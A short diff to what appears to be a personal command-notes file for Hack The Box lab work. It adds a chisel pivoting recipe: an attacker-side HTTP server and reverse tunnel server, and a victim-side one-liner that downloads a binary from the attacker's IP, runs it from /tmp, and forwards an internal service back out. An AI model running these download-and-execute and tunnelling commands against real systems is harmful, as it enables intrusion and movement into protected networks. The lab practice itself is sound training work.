@@ -588,3 +588,8 @@ tmux new -A -s htb -c ~/htb
 
 # firefox on WSLg - detach fully (setsid + </dev/null) so it survives the tmux/WSL session
 setsid firefox-esr "http://spindle.htb/" </dev/null >/dev/null 2>&1 & disown
+
+# chisel pivot - attacker side (serve binary on 7777 + reverse server on 6666)
+cd /usr/bin && python3 -m http.server 7777 & chisel server -p 6666 --reverse
+# chisel pivot - victim side (fetch + reverse-forward internal 172.17.0.1:4000 to attacker localhost:4000)
+curl 10.10.15.0:7777/chisel -o /tmp/c && chmod +x /tmp/c && /tmp/c client 10.10.15.0:6666 R:4000:172.17.0.1:4000
